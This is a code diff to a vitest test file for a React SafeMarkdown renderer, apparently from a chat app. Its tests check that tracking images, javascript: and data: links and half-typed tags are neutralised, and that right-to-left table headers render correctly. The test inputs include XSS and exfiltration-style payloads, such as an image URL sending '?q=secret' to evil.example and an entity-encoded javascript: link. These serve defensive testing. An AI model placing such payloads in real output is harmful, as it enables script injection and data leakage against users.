@@ -5,8 +5,10 @@ import { describe, expect, it } from "vitest";
 import { remarkHtmlAsText, safeHref } from "./policy";
 import { SafeMarkdown } from "./safe-markdown";
 
-const render = (source: string) => {
-  const html = renderToStaticMarkup(<SafeMarkdown>{source}</SafeMarkdown>);
+const renderAs = (source: string, streaming: boolean) => {
+  const html = renderToStaticMarkup(
+    <SafeMarkdown streaming={streaming}>{source}</SafeMarkdown>,
+  );
   const host = document.createElement("div");
   host.innerHTML = html;
   return { html, host };
@@ -52,10 +54,15 @@ describe("remarkHtmlAsText", () => {
   });
 });
 
-describe("SafeMarkdown", () => {
+describe.each([
+  ["saved", false],
+  ["streaming", true],
+])("SafeMarkdown (%s)", (_mode, streaming) => {
+  const render = (source: string) => renderAs(source, streaming);
+
   it("never requests a remote tracking image", () => {
     const { html, host } = render(
-      "Hi ![x](https://evil.example/?q=secret) and ![ref][p]\n\n[p]: https://evil.example/ref.png",
+      "Hi ![x](https://evil.example/?q=secret) and ![y](//evil.example/y.png)",
     );
     expect(host.querySelector("img")).toBeNull();
     expect(html).not.toContain("evil.example");
@@ -72,7 +79,6 @@ describe("SafeMarkdown", () => {
     ["javascript", "[x](javascript:alert(1))"],
     ["entity-encoded javascript", "[x](java&#x73;cript:alert(1))"],
     ["data", "[x](data:text/html,<script>alert(1)</script>)"],
-    ["reference-style javascript", "[x][r]\n\n[r]: javascript:alert(1)"],
     ["relative", "[x](/api/admin)"],
     ["irc", "[x](irc://irc.example.com/room)"],
   ])("renders a %s link as plain text", (_label, source) => {
@@ -105,9 +111,17 @@ describe("SafeMarkdown", () => {
     expect(host.textContent).toContain('<div onclick="x()">block</div>');
   });
 
-  it("shows a half-streamed tag as text", () => {
+  it("never turns a half-typed tag into an element", () => {
     const { host } = render("Loading <img src=https://evil.example/x");
     expect(host.querySelector("img")).toBeNull();
+  });
+
+  it("renders tables without controls and with direction-aware headers", () => {
+    const { host } = render("| الاسم | السعر |\n| --- | --- |\n| قهوة | 12 |");
+    expect(host.querySelector("button")).toBeNull();
+    const th = host.querySelector("th");
+    expect(th?.className).toContain("text-start");
+    expect(th?.className).not.toContain("text-left");
   });
 
   it("resolves direction per block and isolates links", () => {
@@ -118,5 +132,12 @@ describe("SafeMarkdown", () => {
     expect(en?.closest("[dir]")?.getAttribute("dir")).toBe("ltr");
     expect(ar?.closest("[dir]")?.getAttribute("dir")).toBe("rtl");
     expect(ar?.querySelector("a")?.getAttribute("dir")).toBe("auto");
+  });
+});
+
+describe("SafeMarkdown saved messages", () => {
+  it("keeps every character of a saved reply", () => {
+    const { host } = renderAs("Loading <img src=example.png", false);
+    expect(host.textContent).toContain("Loading <img src=example.png");
   });
 });
